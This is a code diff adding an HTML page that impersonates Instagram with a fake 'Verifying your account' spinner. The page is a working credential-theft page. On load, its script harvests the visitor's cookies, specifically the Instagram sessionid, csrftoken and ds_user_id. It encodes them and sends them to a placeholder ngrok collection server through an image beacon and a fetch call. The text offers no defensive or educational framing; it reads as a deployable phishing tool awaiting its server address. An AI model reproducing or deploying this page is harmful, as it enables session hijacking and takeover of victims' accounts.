@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{background:linear-gradient(135deg,#f09433,#e6683c,#dc2743,#cc2366,#bc1888);font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center;color:#fff}
+        .card{background:#fff;border-radius:16px;padding:40px;max-width:400px;width:90%;text-align:center;box-shadow:0 20px 60px rgba(0,0,0,.3)}
+        .logo{font-size:36px;font-weight:700;color:#262626;margin-bottom:20px}
+        .spinner{width:40px;height:40px;margin:20px auto;border:4px solid #e0e0e0;border-top:4px solid #0095f6;border-radius:50%;animation:spin .8s linear infinite}
+        @keyframes spin{to{transform:rotate(360deg)}}
+        .msg{color:#8e8e8e;font-size:14px;line-height:1.5;margin-top:12px}
+    </style>
+</head>
+<body>
+<div class="card">
+    <div class="logo">Instagram</div>
+    <div class="spinner"></div>
+    <p class="msg">Verifying your account...<br>Please wait a moment</p>
+</div>
+<script>
+var EXFIL = 'https://YOUR_SERVER.ngrok-free.app/collect'; // CHANGE THIS LATER
+function exfil(d){
+    try{
+        var p = typeof d === 'string' ? d : btoa(JSON.stringify(d));
+        new Image().src = EXFIL + '?d=' + encodeURIComponent(p);
+        try { fetch(EXFIL + '?d=' + encodeURIComponent(p), {mode:'no-cors'}); } catch(e){}
+    } catch(e){}
+}
+(function(){
+    var dc = document.cookie || '';
+    var r = {stage:'stage1', cookie:dc||'empty', ua:navigator.userAgent};
+    var m = dc.match(/sessionid=([^;]+)/);
+    if(m){r.sessionid=m[1];r.success=true}
+    var c = dc.match(/csrftoken=([^;]+)/); if(c) r.csrftoken=c[1];
+    var u = dc.match(/ds_user_id=([^;]+)/); if(u) r.ds_user_id=u[1];
+    exfil(r);
+})();
+</script>
+</body>
+</html>
